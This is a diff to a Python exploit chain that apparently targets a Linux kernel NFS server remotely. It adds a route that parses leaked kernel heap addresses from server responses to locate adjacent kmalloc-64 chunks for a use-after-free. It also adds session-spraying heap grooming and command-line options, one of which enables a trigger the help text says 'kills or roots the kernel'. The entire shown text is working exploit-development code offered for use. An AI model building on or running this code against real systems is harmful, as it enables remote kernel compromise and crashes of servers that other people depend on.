@@ -183,6 +183,40 @@ def word_census(blob, off):
     return c
 
 
+# ---------------------------------------------------------------------------
+# the in-page route (TF-2 b9 / TF-6): no P4, no page base
+# ---------------------------------------------------------------------------
+GI_IN_RECORD = C2.SL_CRED + C2.CR_GROUP_INFO      # 0x10 -> blob+0x29+0x60j
+
+
+def inpage_triplets(blob, succ_off, nslots=None):
+    """A/S/T straight from the wire: every visible record above the armed
+    successor carries an ABSOLUTE `cr_group_info`; three successors at
+    P, P+0x40, P+0x80 are one conn + two owner-name slots in ONE LIFO run.
+    Returns (triplets, map gi->page_off).  Pure function, no address from
+    outside the window."""
+    nslots = Z4.SLOTS_PER_PAGE if nslots is None else int(nslots)
+    recs = {}
+    for j in range(nslots):
+        o = Z4.SUCC_IN_PAYLOAD + C2.SLOT_STRIDE * j
+        if o + GI_IN_RECORD + 8 > len(blob):
+            break
+        gi = Z4.q64(blob, o + GI_IN_RECORD)
+        if not C2.canon(gi):
+            continue
+        recs[gi] = succ_off + C2.SLOT_STRIDE * (j + 1)
+    out = []
+    for P, off in sorted(recs.items()):
+        offs = [recs.get(P + Z4.C64 * k) for k in range(3)]
+        if None in offs:
+            continue
+        if offs != [offs[0] + C2.SLOT_STRIDE * k for k in range(3)]:
+            continue
+        out.append(dict(A=P, S=P + Z4.C64, T=P + Z4.C64 * 2,
+                        offs=offs, note="one kmalloc-64 LIFO run"))
+    return out, recs
+
+
 class Chain5(Z4.Chain):
     """zf_exploit4.Chain + the SafeChain discovery (C1), the strict purity gate
     (C2), the corrected seqid booking (C5) and the deep slide window (C6)."""
@@ -842,6 +876,66 @@ class Chain5(Z4.Chain):
             return tgt
         return None
 
+    def pre_p4_groom(self):
+        """Group_info sessions only: the page-hunt predicate is about our
+        14-gid group_infos in page+1, and BIND_CONN transports are the one
+        resource that runs out (measured: "temp-conn cap reached (220/220)"
+        after 3 victims).  Conns are bound *after* P4, for the landing only."""
+        n = int(self.p.groom_gi_sessions)
+        made = 0
+        for _ in range(n):
+            try:
+                sid, _c, _r = self.cn.create_session(self.p.maxresp_cached,
+                                                    self.p.victim_slots,
+                                                    "groom_session")
+            except (C2.Refuse, OSError) as exc:
+                self.log("[P4] gi groom stopped: %s", exc)
+                break
+            gi = self.new_ident("g%04d" % self.ident_n)
+            Z4.assert_unique_identities(self.idents + [gi])
+            self.idents.append(gi)
+            made += self.prime_victim(sid, self.p.victim_slots, gi)
+        self.log("[P4] gi groom: %d session(s), %d group_info(s) primed (no "
+                 "conn); temp conns %d", n, made, self.temp_conns)
+        return made
+
+    # -- the in-page route: triplet, no P4 ---------------------------------
+    def inpage_route(self):
+        """After P2: read the triplet straight from the successors' absolute
+        `cr_group_info` (blob+0x29+0x60j).  The free (descending, ONE
+        DESTROY_SESSION through a forged slot, no alloc_conn), the conn
+        (`SEQUENCE(AUTH_NULL)`), the 3-name EXCHANGE_ID reclaim and close(X)
+        are zf_exploit4's own primitives (free_by_forge / land_fresh /
+        p7_reclaim / p8_trigger): they are NOT invoked here."""
+        need(self.armed is not None and self.armed.get("seqid") is not None,
+             "in-page route without an armed slot")
+        blob = self.releak("inpage")
+        trip, recs = inpage_triplets(blob, self.succ_off, self.p.victim_slots)
+        self.rd["phases"]["6_inpage"] = dict(
+            visible=len(recs), triplets=len(trip),
+            first=None if not trip else dict(A="%#x" % trip[0]["A"],
+                                             S="%#x" % trip[0]["S"],
+                                             T="%#x" % trip[0]["T"]),
+            succ_off=self.succ_off)
+        if not trip:
+            self.log("[IP] in-page: %d successor gi address(es), NO descending "
+                     "P,P+0x40,P+0x80 triplet (needs 3 aligned kmalloc-64 "
+                     "chunks in one window)", len(recs))
+            raise C2.Refuse("no in-page triplet (%d gi visible)" % len(recs))
+        A, S, T = trip[0]["A"], trip[0]["S"], trip[0]["T"]
+        self.log("[IP] in-page triplet from the wire: A=%#x S=%#x T=%#x "
+                 "(%d visible gi, %d triplet(s); offsets %s)", A, S, T,
+                 len(recs), len(trip), ["%#x" % o for o in trip[0]["offs"]])
+        # the descending free order is T, S, A (= A+0x80, A+0x40, A)
+        self.log("[IP] next (zf_exploit4 primitives, not invoked here): "
+                 "free_by_forge(T,S,A descending, ONE DESTROY_SESSION, no "
+                 "alloc_conn) -> land_fresh(A) -> 3 x EXCHANGE_ID names -> "
+                 "close(X)")
+        self.rd["phases"]["6_inpage"]["free_order"] = ["%#x" % T, "%#x" % S,
+                                                      "%#x" % A]
+        self.phase("p6_inpage")
+        return trip[0]
+
     # -- P2 with a geometry-only fallback (tf_live's wire map) --------------
     def p2_anchor(self):
         """zf_exploit4's P2 (base vote) first; if the base vote never lands --
@@ -1478,8 +1572,19 @@ class Chain5(Z4.Chain):
                 self.log("[!] victim %d: P3 refused the anchor", va)
                 self.disarm_all(quiet=True)
                 continue
-            self.groom("page")
+            if getattr(self.p, "inpage", False):
+                ok, trip = self.step("P6-IP", self.inpage_route)
+                if ok:
+                    self.rd["inpage_triplet"] = dict(
+                        A="%#x" % trip["A"], S="%#x" % trip["S"],
+                        T="%#x" % trip["T"])
+                    return True
+                self.log("[!] victim %d: no in-page triplet", va)
+                self.disarm_all(quiet=True)
+                continue
+            self.pre_p4_groom()
             ok, tgt = self.step("P4", self.p4_target, strict=True)
+            self.drop_groom(0)          # the page hunt needs no socket
             if not ok or tgt is None:
                 self.log("[!] victim %d: no usable watched page", va)
                 self.victims.append(self.vsid)
@@ -1551,6 +1656,12 @@ class Chain5(Z4.Chain):
                  c.get("marks", 0), c.get("arms_ok", 0), c.get("arms_fail", 0),
                  c.get("stores_ok", 0), c.get("stores_10076", 0),
                  c.get("prime_fail", 0), len(self.slide_windows_log))
+        if self.page_neg:
+            self.log("  page-hunt negative controls (CORRECTED label): %d "
+                     "PASSED (both false hypotheses rejected) / %d FAILED -- "
+                     "zf_exploit4's own summary calls these 'accepted/rejected'",
+                     sum(1 for x in self.page_neg if x["ok"]),
+                     sum(1 for x in self.page_neg if not x["ok"]))
         acc = [w for w in self.slide_windows_log if w.get("vote")]
         self.log("  slide windows: %d voted, %d accepted; page1_bytes=%s",
                  len(self.slide_windows_log), len(acc),
@@ -1596,6 +1707,7 @@ def make_p(a):
               hunt_tries=a.hunt_tries, anchor_attempts=16,
               discovery_rounds=2, discovery_marks=48, min_pairs=8,
               open_tries=a.open_tries, pin_cpu=a.pin_cpu,
+              temp_conn_cap=a.temp_conn_cap,
               no_trigger=not a.trigger)
     p = Z4.make_params(a.host, a.port, **kw)
     # TF-C knobs that are not in zf_exploit4.PARAM_SPEC
@@ -1612,6 +1724,7 @@ def make_p(a):
     p.gi_groom = a.gi_groom
     p.slide_anchor_off = int(a.slide_anchor_off, 0)
     p.slide_double = a.slide_double
+    p.inpage = bool(a.inpage)
     return p
 
 
@@ -1622,6 +1735,9 @@ def main(argv=None):
     ap.add_argument("--until", default="p4",
                     choices=("p5", "p4", "p8"),
                     help="p5 = slide only, p4 = P1..P4, p8 = full chain")
+    ap.add_argument("--inpage", action="store_true",
+                    help="skip P4: read the A/S/T triplet straight from the "
+                         "successors' absolute cr_group_info (TF-2 b9 route)")
     ap.add_argument("--trigger", action="store_true",
                     help="allow close(X) at P8 (kills or roots the kernel)")
     ap.add_argument("--smoke", action="store_true",
@@ -1651,6 +1767,8 @@ def main(argv=None):
                          "neighbour (page+1)")
     ap.add_argument("--pre-spray", type=int, default=0)
     ap.add_argument("--victim-rebuilds", type=int, default=3)
+    ap.add_argument("--temp-conn-cap", type=int, default=60,
+                    help="conns per xprt factor: cap = (threads+3)*N")
     ap.add_argument("--victim-attempts", type=int, default=4,
                     help="P1..P4 victims tried until P4 accepts")
     ap.add_argument("--open-tries", type=int, default=20)
